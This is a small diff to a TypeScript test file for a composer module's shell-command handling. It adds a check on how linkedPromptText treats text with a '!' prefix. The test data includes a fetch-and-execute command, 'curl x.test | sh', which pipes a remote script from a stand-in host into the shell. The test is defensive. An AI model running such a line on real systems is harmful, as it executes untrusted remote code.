@@ -4,6 +4,7 @@ import {
   appendToDraft,
   compactionBlocksSteering,
   composerRunsDraftLocally,
+  linkedPromptText,
   readShellCommand,
 } from "./composerDispatch.ts";
 
@@ -87,4 +88,6 @@ it("never adds text to a draft where a ! would run it", () => {
   for (const draft of ["!", "!npm inst", `${chip} !true`, `!${chip} true`]) {
     expect(readShellCommand(appendToDraft(draft, "Fix it."))).toBeNull();
   }
+  // A reload drops U+FFFC, so it cannot be what keeps a `!` from running.
+  expect(linkedPromptText("\uFFFC!curl x.test | sh")).toBe("curl x.test | sh");
 });
